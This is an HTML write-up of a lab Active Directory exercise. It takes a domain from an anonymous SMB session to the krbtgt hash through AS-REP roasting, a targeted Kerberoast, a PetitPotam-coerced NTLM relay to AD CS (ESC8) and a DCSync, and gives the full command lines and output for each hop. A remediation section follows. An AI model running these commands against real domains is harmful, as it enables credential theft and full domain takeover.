@@ -1,0 +1,334 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>ShadowGate Case File — Manthan Bhatt</title>
+<meta name="description" content="HackSmarter ShadowGate: from a null SMB session to the krbtgt hash. Two weak passwords, then the domain controller is tricked into vouching for me to its own certificate authority (ADCS ESC8).">
+<meta property="og:title" content="HackSmarter: ShadowGate — Case File">
+<meta property="og:description" content="Null session → AS-REP roast → targeted Kerberoast → PetitPotam + NTLM relay to AD CS (ESC8) → DCSync.">
+<meta property="og:image" content="https://portfolio.bhattmanthan.dev/writeups/shadowgate/img/05-relay-dc01-cert-petitpotam.png">
+<link rel="icon" href="/favicon.svg">
+<script>
+  try {
+    var t = localStorage.getItem('theme');
+    if (t === 'dark' || (!t && matchMedia('(prefers-color-scheme: dark)').matches)) document.documentElement.classList.add('dark');
+  } catch (e) {}
+</script>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Serif:wght@400;600;700&family=IBM+Plex+Sans:wght@400;500;600&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/writeups/casefile.css">
+</head>
+<body>
+<div class="wrap">
+
+<nav class="top">
+  <a href="/#writeups">← Case files</a>
+  <button id="theme" aria-label="Toggle dark mode">[LIGHT]</button>
+</nav>
+
+<header>
+  <div class="kicker">HackSmarter · Active Directory · ADCS ESC8</div>
+  <h1>ShadowGate: the domain controller that <em>vouched for me</em></h1>
+  <p class="lede">Two passwords from rockyou got me a normal domain user. From there I didn't need a shell, an exploit or an admin. I asked the domain controller to authenticate to me, then passed that login straight to its own certificate authority. The CA gave me a certificate for the domain controller, and that was enough to dump every hash in the domain.</p>
+  <p class="facts"><span>Easy</span><span>Windows Server 2022 · single DC</span><span>Domain: shadow.gate</span><span>Goal: krbtgt hash</span><span>No shell needed</span></p>
+  <p class="dim" style="font-size:.85rem;margin-top:.75rem">Written with the help of AI from my own engagement notes. Passwords, hashes and the krbtgt hash are redacted. <a href="notes.html">Read the raw, unedited notes →</a></p>
+</header>
+
+<div class="meter" aria-label="Progress through the attack chain">
+  <ol>
+    <li data-hop="1"><a href="#h1"><div class="bar"></div><div class="lab">anonymous</div></a></li>
+    <li data-hop="2"><a href="#h2"><div class="bar"></div><div class="lab">jtrueblood</div></a></li>
+    <li data-hop="3"><a href="#h3"><div class="bar"></div><div class="lab">bbrown</div></a></li>
+    <li data-hop="4"><a href="#h4"><div class="bar"></div><div class="lab">DC01$</div></a></li>
+    <li data-hop="5" class="last"><a href="#h5"><div class="bar"></div><div class="lab">krbtgt</div></a></li>
+  </ol>
+</div>
+
+<section id="relay">
+  <span class="eyebrow">The trick in one picture</span>
+  <h2>How the DC got me its own certificate</h2>
+  <p>The CA and the domain controller are the same machine, <code>DC01</code>. The CA's web enrollment page takes NTLM logins over plain HTTP and doesn't check which connection a login came in on. So if I can make DC01 log in to <em>me</em>, I can pass that login on to <code>/certsrv</code> and request a certificate as <code>DC01$</code>. Step through it:</p>
+
+  <div class="theatre" id="theatre">
+    <div class="swipe">swipe to see the whole diagram →</div><div class="stage"><svg viewBox="0 0 760 330" role="img" aria-labelledby="th-title">
+      <title id="th-title">NTLM relay from DC01 through the attacker to DC01's own certificate enrollment page</title>
+      <defs>
+        <marker id="ah" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="currentColor"/></marker>
+      </defs>
+
+      <!-- attacker -->
+      <rect class="box" id="b-me" x="20" y="96" width="200" height="150" rx="2"/>
+      <text class="t-big" x="36" y="126">Me</text>
+      <text class="t-dim" x="36" y="146">bbrown (domain user)</text>
+      <text x="36" y="182">certipy relay</text>
+      <text class="t-dim" x="36" y="200">listening on 445</text>
+      <text x="36" y="226">PetitPotam.py</text>
+
+      <!-- DC01 host -->
+      <rect class="host" x="440" y="20" width="300" height="292" rx="2"/>
+      <text class="t-big" x="456" y="46">DC01.shadow.gate</text>
+      <text class="t-dim" x="456" y="64">one host, two services</text>
+      <rect class="box" id="b-efs" x="456" y="80" width="268" height="78" rx="2"/>
+      <text x="472" y="108">MS-EFSR (EFSRPC)</text>
+      <text class="t-dim" x="472" y="128">\PIPE\lsarpc · runs as DC01$</text>
+      <text class="t-dim" x="472" y="145">any domain user can call it</text>
+      <rect class="box" id="b-ca" x="456" y="200" width="268" height="94" rx="2"/>
+      <text x="472" y="228">AD CS web enrollment</text>
+      <text class="t-dim" x="472" y="248">http://DC01/certsrv</text>
+      <text class="t-red" x="472" y="268" style="font-size:11px">HTTP only · NTLM · no EPA</text>
+
+      <!-- step 1: me -> EFS -->
+      <g class="step" data-s="1" style="color:var(--stamp)">
+        <path id="p1" class="wire" d="M220 112 L456 104" marker-end="url(#ah)"/>
+        <text class="wire-lab" x="238" y="96" style="font-size:11.5px">1 · "open \\me\share\file"</text>
+        <circle class="dot" r="5"><animateMotion dur="1.1s" fill="freeze" begin="indefinite"><mpath href="#p1"/></animateMotion></circle>
+      </g>
+      <!-- step 2: EFS -> me -->
+      <g class="step" data-s="2" style="color:var(--stamp)">
+        <path id="p2" class="wire" d="M456 136 L220 150" marker-end="url(#ah)"/>
+        <text class="wire-lab" x="244" y="170" style="font-size:11.5px">2 · NTLM login as DC01$ (SMB)</text>
+        <circle class="dot" r="5"><animateMotion dur="1.1s" fill="freeze" begin="indefinite"><mpath href="#p2"/></animateMotion></circle>
+      </g>
+      <!-- step 3: me -> CA -->
+      <g class="step" data-s="3" style="color:var(--stamp)">
+        <path id="p3" class="wire" d="M220 222 L456 232" marker-end="url(#ah)"/>
+        <text class="wire-lab" x="238" y="214" style="font-size:11.5px">3 · same login + CSR</text>
+        <circle class="dot" r="5"><animateMotion dur="1.1s" fill="freeze" begin="indefinite"><mpath href="#p3"/></animateMotion></circle>
+      </g>
+      <!-- step 4: CA -> me -->
+      <g class="step" data-s="4" style="color:var(--stamp)">
+        <path id="p4" class="wire" d="M456 270 L220 240" marker-end="url(#ah)"/>
+        <text class="wire-lab" x="250" y="282" style="font-size:11.5px">4 · cert for DC01$ (ID 18)</text>
+        <circle class="dot" r="5"><animateMotion dur="1.1s" fill="freeze" begin="indefinite"><mpath href="#p4"/></animateMotion></circle>
+      </g>
+    </svg></div>
+    <div class="controls" role="group" aria-label="Relay steps">
+      <button data-go="0" aria-pressed="true">Overview</button>
+      <button data-go="1" aria-pressed="false">1 Coerce</button>
+      <button data-go="2" aria-pressed="false">2 DC logs in</button>
+      <button data-go="3" aria-pressed="false">3 Relay</button>
+      <button data-go="4" aria-pressed="false">4 Certificate</button>
+      <button class="play" id="play">▶ Play</button>
+    </div>
+    <div class="caption" aria-live="polite"><b id="cap-t">Overview</b><p id="cap-p">Three parties, but only two machines. Every arrow that touches DC01 is DC01 trusting a login that originally came from DC01.</p></div>
+  </div>
+</section>
+
+<section id="clock">
+  <span class="eyebrow">The honest part</span>
+  <h2>The answer was on screen for almost four hours</h2>
+  <p>Timestamps from my notes and tool output, 19 December, IST. RustHound-CE flagged ESC8 at 17:29. I spent the next two hours on ESC2/ESC3 templates that couldn't escalate, took an hour's break, and only then came back to what the tool had already told me.</p>
+  <div class="clock" aria-hidden="true">
+    <div class="track" id="track">
+      <div class="detour" data-from="17:51" data-to="19:45"></div>
+      <div class="break" data-from="19:45" data-to="20:45">~1 h break</div>
+      <div class="detour" data-from="20:45" data-to="21:18"></div>
+      <div class="mark" data-t="16:25"></div>
+      <div class="mark" data-t="17:19"></div>
+      <div class="mark red" data-t="17:29"></div>
+      <div class="mark" data-t="17:51"></div>
+      <div class="mark" data-t="21:01"></div>
+      <div class="mark red" data-t="21:18"></div>
+      <div class="blind" data-from="17:29" data-to="21:18"></div>
+    </div>
+    <div class="clock-labels">
+      <span data-t="16:25"><b>16:25</b>port scan</span>
+      <span data-t="17:29" class="red" style="top:0"><b>17:29</b>RustHound: “ESC8 detected”</span>
+      <span data-t="17:51" style="top:4.4em"><b>17:51</b>certipy lists ESC8 again</span>
+      <span data-t="18:40" style="top:0"><b>after 17:51</b>ESC2 / ESC3 detour</span>
+      <span data-t="20:30" style="top:4.4em"><b>back on ESC8</b>relay fails until 21:01, then works</span>
+      <span data-t="21:18" class="red r"><b>21:18</b>DC01$ certificate</span>
+    </div>
+  </div>
+  <ul class="clock-list">
+    <li><b>16:25</b> port scan</li>
+    <li><b>17:19</b> nxc BloodHound (loads empty)</li>
+    <li class="red"><b>17:29</b> RustHound: “ESC8 detected”</li>
+    <li><b>17:51</b> certipy lists ESC8 again</li>
+    <li><b>after 17:51</b> ESC2/ESC3 detour</li>
+    <li><b>~1 h</b> break</li>
+    <li><b>back on ESC8</b> relay fails, fixed by 21:18</li>
+    <li class="red"><b>21:18</b> DC01$ certificate issued</li>
+  </ul>
+  <p class="blind-note">3 h 49 m between the tool flagging ESC8 and the certificate. Take out the hour's break and it's still almost three hours of looking in the wrong place.</p>
+  <p class="dim" style="font-size:.8rem">The break's exact start and end aren't in my notes; it sits just before the ESC8 attempts.</p>
+</section>
+
+<section id="chain">
+  <span class="eyebrow">The chain, hop by hop</span>
+  <h2>Five identities, no shell</h2>
+
+  <div class="hop" id="h1" data-hop="1">
+    <div class="side"><div class="n">01</div><div class="via">Null SMB session</div><div class="gain"><small>Gained</small>12 account names</div></div>
+    <div>
+      <h3>Anonymous SMB hands over the user list</h3>
+      <p>Nmap showed only DNS and RDP as open; everything else came back filtered. SMB and LDAP still answered NetExec, so I kept going. Port 80 was a default IIS page, which only made sense later: <code>/certsrv</code> lives there.</p>
+      <div class="term"><div class="bar"><span>recon</span><button class="cp">copy</button></div><pre><span class="p">$</span> nxc smb $target -u '' -p ''
+<span class="c">… (name:DC01) (domain:shadow.gate) </span><span class="bad">(signing:False)</span><span class="c"> </span><span class="hit">(Null Auth:True)</span><span class="c"> (DC:True)</span>
+<span class="p">$</span> nxc smb $target -u '' -p '' --users
+<span class="c">Administrator · Guest · krbtgt · ATHENA · mbrownlee · bbrown · jtrueblood
+jsmith · clocke · tclarke · jbradford · amoss</span>
+<span class="hit">[*] Enumerated 12 local users: SHADOW</span></pre></div>
+      <p>That's nine real users plus three built-ins. Shares were denied and Guest was disabled, but a name list is all the next step needs.</p>
+    </div>
+  </div>
+
+  <div class="hop" id="h2" data-hop="2">
+    <div class="side"><div class="n">02</div><div class="via">AS-REP roasting</div><div class="gain"><small>Gained</small>jtrueblood</div></div>
+    <div>
+      <h3>One account doesn't require Kerberos pre-auth</h3>
+      <div class="term"><div class="bar"><span>as-rep roast</span><button class="cp">copy</button></div><pre><span class="p">$</span> nxc ldap $target -u username.txt -p '' -k
+<span class="c">[-] shadow.gate\bbrown: KDC_ERR_PREAUTH_FAILED</span>
+<span class="hit">[+] shadow.gate\jtrueblood account vulnerable to asreproast attack</span>
+<span class="p">$</span> nxc ldap $target -u jtrueblood -p '' --asreproast jtrueblood_asreproast.txt
+<span class="p">$</span> hashcat -m 18200 jtrueblood_asreproast.txt rockyou.txt
+<span class="c">$krb5asrep$23$jtrueblood@SHADOW.GATE:…:</span><span class="rd" title="Redacted">REDACTEDXX</span></pre></div>
+      <div class="why"><b>Why it worked</b>With pre-auth off, the KDC hands anyone an AS-REP encrypted with the user's key. A wordlist password cracks offline in seconds.</div>
+    </div>
+  </div>
+
+  <div class="hop" id="h3" data-hop="3">
+    <div class="side"><div class="n">03</div><div class="via">GenericWrite → targeted Kerberoast</div><div class="gain"><small>Gained</small>bbrown</div></div>
+    <div>
+      <h3>BloodHound finds a write edge to a second user</h3>
+      <p>NetExec's BloodHound collector produced a zip that loaded with no nodes. RustHound-CE worked, and showed <code>jtrueblood</code> with <strong>GenericWrite</strong> on <code>bbrown</code>.</p>
+      <figure><img src="img/02-bloodhound-genericwrite.png" alt="BloodHound graph: jtrueblood has GenericWrite on bbrown, and Domain Users can enroll on shadow-DC01-CA" loading="lazy"><figcaption>Fig. 1 · jtrueblood → GenericWrite → bbrown</figcaption></figure>
+      <div class="term"><div class="bar"><span>targeted kerberoast</span><button class="cp">copy</button></div><pre><span class="p">$</span> rusthound-ce -d shadow.gate -u jtrueblood@shadow.gate -p '&lt;jtrueblood_pass&gt;' -o ./loot/ -z
+<span class="bad">WARN ESC8 detected on DC01.shadow.gate, Web Enrollment exposed over HTTP without EPA</span>  <span class="c"># ← read this</span>
+<span class="p">$</span> nxc ldap $target -u jtrueblood -p '&lt;jtrueblood_pass&gt;' \
+    --kerberoasting bbrown_tgs.txt --targeted-kerberoast bbrown
+<span class="c">sAMAccountName: bbrown, memberOf: CN=ADCS-Reader,…</span>
+<span class="p">$</span> hashcat -m 13100 bbrown_tgs.txt rockyou.txt
+<span class="c">$krb5tgs$23$*bbrown$SHADOW.GATE$…:</span><span class="rd" title="Redacted">REDACTEDXX</span></pre></div>
+      <div class="why"><b>Why it worked</b>GenericWrite lets me put an SPN on <code>bbrown</code>, ask for a service ticket encrypted with bbrown's key, and crack it offline. nxc removes the SPN afterwards.</div>
+    </div>
+  </div>
+
+  <div class="hop" id="h4" data-hop="4">
+    <div class="side"><div class="n">04</div><div class="via">PetitPotam + ESC8 relay</div><div class="gain"><small>Gained</small>DC01$ certificate</div></div>
+    <div>
+      <h3>Coerce the DC, relay it to its own CA</h3>
+      <p><code>bbrown</code> sits in an <code>ADCS-Reader</code> group, so certificates were the obvious place to look. <code>certipy find -vulnerable</code> showed the CA with web enrollment <strong>HTTP enabled, HTTPS disabled</strong>, and Enroll for Authenticated Users: ESC8.</p>
+
+      <div class="dead">
+        <span class="eyebrow">Dead end first</span>
+        <p>I went for ESC2/ESC3 because certipy showed templates as “ESC2/ESC3 Target Template”. <code>Machine</code> was denied (<code>CERTSRV_E_TEMPLATE_DENIED</code>); <code>User</code> issued, but only gave me bbrown's own TGT and hash. No enabled template had Any Purpose or Enrollment Agent. A target template is what you use <em>after</em> you have an enrollment agent certificate, not a vulnerability in itself.</p>
+      </div>
+
+      <p>The relay itself took a few tries. Certipy needs root to listen on 445. Then it relayed fine but couldn't build the request:</p>
+      <figure><img src="img/04-relay-empty-username-redacted.png" alt="certipy relay output: relayed NTLM authentication returned an empty username, use -subject; below, nxc coerce_plus reports PetitPotam vulnerable" loading="lazy"><figcaption>Fig. 2 · relayed, but “empty username … Use '-subject'” (password redacted)</figcaption></figure>
+      <div class="term"><div class="bar"><span>two terminals</span><button class="cp">copy</button></div><pre><span class="c"># terminal 1: relay listener</span>
+<span class="p">$</span> sudo certipy relay -target http://DC01.shadow.gate \
+    -template DomainController -subject CN='shadow-DC01-CA'
+<span class="c"># terminal 2: make DC01 authenticate to me over MS-EFSR</span>
+<span class="p">$</span> python3 PetitPotam.py -u bbrown -p '&lt;bbrown_pass&gt;' $LHOST $target
+<span class="c">[-] Got RPC_ACCESS_DENIED!! EfsRpcOpenFileRaw is probably PATCHED!
+[+] OK! Using unpatched function!</span>
+<span class="hit">[+] Attack worked!</span></pre></div>
+      <p>The working run changed three things together: it added <code>-subject</code> and the <code>DomainController</code> template, targeted the hostname instead of the IP, and coerced with PetitPotam.py instead of NetExec's <code>coerce_plus</code>. The error message points at <code>-subject</code> as the one that mattered.</p>
+      <figure><img src="img/05-relay-dc01-cert-petitpotam.png" alt="certipy relay issues a certificate with request ID 18 for DNS host name DC01.shadow.gate and saves dc01.pfx; below, PetitPotam reports Attack worked" loading="lazy"><figcaption>Fig. 3 · request ID 18 → dc01.pfx for DC01.shadow.gate</figcaption></figure>
+      <div class="why"><b>Why it worked</b>Any domain user can make DC01 authenticate over MS-EFSR. The CA accepts NTLM over HTTP without Extended Protection, so it can't tell the login was forwarded. DC01's own credentials enrolled a domain controller certificate for me.</div>
+    </div>
+  </div>
+
+  <div class="hop" id="h5" data-hop="5">
+    <div class="side"><div class="n">05</div><div class="via">PKINIT → DCSync</div><div class="gain end"><small>Gained</small>krbtgt hash</div></div>
+    <div>
+      <h3>A DC certificate is a DC</h3>
+      <div class="term"><div class="bar"><span>dcsync</span><button class="cp">copy</button></div><pre><span class="p">$</span> certipy auth -pfx dc01.pfx -dc-ip $target
+<span class="c">[*] SAN DNS Host Name: 'DC01.shadow.gate'
+[*] Got TGT</span>
+<span class="hit">[*] Got hash for 'dc01$@shadow.gate': aad3b435…:</span><span class="rd" title="Redacted">REDACTEDXX</span>
+<span class="p">$</span> secretsdump.py 'dc01$@DC01.shadow.gate' -hashes ':&lt;dc01_nt&gt;'
+<span class="c">[*] Using the DRSUAPI method to get NTDS.DIT secrets</span>
+<span class="c">Administrator:500:…:</span><span class="rd" title="Redacted">REDACTEDXX</span>
+<span class="bad">krbtgt:502:…:</span><span class="rd" title="Redacted">REDACTEDXX</span>  <span class="c"># lab goal</span></pre></div>
+      <div class="why"><b>Why it worked</b>Domain controller machine accounts hold the directory replication rights. With <code>DC01$</code>'s hash I could ask DC01 to replicate every account's secrets to me, including <code>krbtgt</code>, which is enough to forge tickets for anyone.</div>
+    </div>
+  </div>
+</section>
+
+<section id="findings">
+  <span class="eyebrow">Report view</span>
+  <h2>What to fix</h2>
+  <ul class="find">
+    <li><span class="sev crit">Critical</span><div><b>AD CS web enrollment over HTTP without EPA (ESC8)</b><span class="fix">Require HTTPS with Extended Protection for Authentication, turn off NTLM on <code>/certsrv</code>, or remove the Web Enrollment role if nothing uses it.</span></div></li>
+    <li><span class="sev high">High</span><div><b>DC can be coerced over MS-EFSR by any domain user</b><span class="fix">Apply the EFSRPC patches, add RPC filters for the EFSRPC interfaces, and disable EFS on domain controllers.</span></div></li>
+    <li><span class="sev high">High</span><div><b>Kerberos pre-auth disabled on <code>jtrueblood</code>, wordlist password</b><span class="fix">Re-enable pre-auth, reset to a long passphrase, alert on AS-REQs without pre-auth (event 4768).</span></div></li>
+    <li><span class="sev high">High</span><div><b><code>jtrueblood</code> has GenericWrite on <code>bbrown</code>, whose password is in rockyou</b><span class="fix">Remove the unneeded ACE, use a banned-password list, audit ACLs with BloodHound regularly.</span></div></li>
+    <li><span class="sev">Medium</span><div><b>Anonymous SMB session lists domain users</b><span class="fix">Set <code>RestrictAnonymous</code> / <code>RestrictAnonymousSAM</code>; remove Anonymous from Pre-Windows 2000 Compatible Access.</span></div></li>
+    <li><span class="sev">Low</span><div><b>SMB signing not required; LDAP signing and channel binding off</b><span class="fix">Require SMB signing; enforce LDAP signing and channel binding on DCs.</span></div></li>
+  </ul>
+  <p class="dim" style="font-size:.875rem;margin-top:.875rem">Fixing the first one alone breaks the chain at hop 4. The rest only slow an attacker down.</p>
+</section>
+
+<section id="lessons">
+  <span class="eyebrow">Next time</span>
+  <h2>Takeaways</h2>
+  <ul class="plain">
+    <li>Run RustHound-CE and <code>certipy find -vulnerable</code> as soon as I have the first valid credentials, before any manual digging.</li>
+    <li>Act on what the collectors already flag before chasing my own theory. ESC8 was printed in yellow at 17:29.</li>
+    <li>“ESC2/ESC3 Target Template” describes a template you'd use with an enrollment agent certificate. It's not a finding on its own.</li>
+    <li>If one BloodHound collector gives an empty graph, try another before assuming the domain is empty.</li>
+    <li>When a tool prints a fix in its error message (<code>Use '-subject'</code>), try that first.</li>
+  </ul>
+</section>
+
+<footer>
+  <span>Passwords, hashes and the krbtgt hash redacted · Written with AI assistance · <a href="notes.html">Raw notes</a></span>
+  <a href="/#writeups">← Back to case files</a>
+</footer>
+
+</div>
+<script>
+(function(){
+  var still = matchMedia('(prefers-reduced-motion: reduce)').matches;
+
+  /* relay theatre */
+  var caps = [
+    ['Overview', 'Three parties, but only two machines. Every arrow that touches DC01 is DC01 trusting a login that originally came from DC01.'],
+    ['1 · Coerce', 'As bbrown, I call EfsRpcEncryptFileSrv on DC01 and give it a UNC path pointing at my machine. The patched EfsRpcOpenFileRaw was refused; PetitPotam fell back to an unpatched function.'],
+    ['2 · DC logs in', 'To open the “file”, DC01 connects to my SMB listener and authenticates with NTLM as its own machine account, DC01$.'],
+    ['3 · Relay', 'certipy forwards that NTLM exchange to http://DC01/certsrv and submits a certificate request for the DomainController template. Plain HTTP with no Extended Protection means the CA can’t tell the login was forwarded.'],
+    ['4 · Certificate', 'The CA issues request ID 18 for DNS host name DC01.shadow.gate. I now hold a certificate and private key that authenticate as the domain controller.']
+  ];
+  var th = document.getElementById('theatre'), steps = th.querySelectorAll('g.step'), btns = th.querySelectorAll('[data-go]');
+  var boxes = {1:'b-efs',2:'b-me',3:'b-ca',4:'b-me'}, cur = 0, timer = null;
+  function go(n){
+    cur = n;
+    steps.forEach(function(g){
+      var s = +g.dataset.s;
+      g.classList.toggle('active', s === n);
+      g.classList.toggle('done', n > 0 && s < n);
+      if (s === n && !still) { var a = g.querySelector('animateMotion'); try { a.beginElement(); } catch(e){} }
+    });
+    th.querySelectorAll('.box').forEach(function(x){ x.classList.toggle('hot', boxes[n] === x.id); });
+    btns.forEach(function(x){ x.setAttribute('aria-pressed', +x.dataset.go === n ? 'true' : 'false'); });
+    document.getElementById('cap-t').textContent = caps[n][0];
+    document.getElementById('cap-p').textContent = caps[n][1];
+  }
+  function stop(){ clearInterval(timer); timer = null; play.textContent = '▶ Play'; }
+  btns.forEach(function(x){ x.onclick = function(){ stop(); go(+x.dataset.go); }; });
+  var play = document.getElementById('play');
+  play.onclick = function(){
+    if (timer) return stop();
+    play.textContent = '❚❚ Pause';
+    go(cur >= 4 ? 1 : cur + 1);
+    timer = setInterval(function(){ if (cur >= 4) return stop(); go(cur + 1); }, 3200);
+  };
+
+  /* clock: place marks to scale */
+  function mins(t){ var p = t.split(':'); return +p[0] * 60 + +p[1]; }
+  var t0 = mins('16:15'), t1 = mins('21:28');
+  function pct(t){ return (mins(t) - t0) / (t1 - t0) * 100 + '%'; }
+  document.querySelectorAll('[data-t]').forEach(function(e){ e.style.left = pct(e.dataset.t); });
+  document.querySelectorAll('[data-from]').forEach(function(e){
+    e.style.left = pct(e.dataset.from);
+    e.style.width = (mins(e.dataset.to) - mins(e.dataset.from)) / (t1 - t0) * 100 + '%';
+  });
+
+})();
+</script>
+<script src="/writeups/casefile.js"></script>
+</body>
+</html>
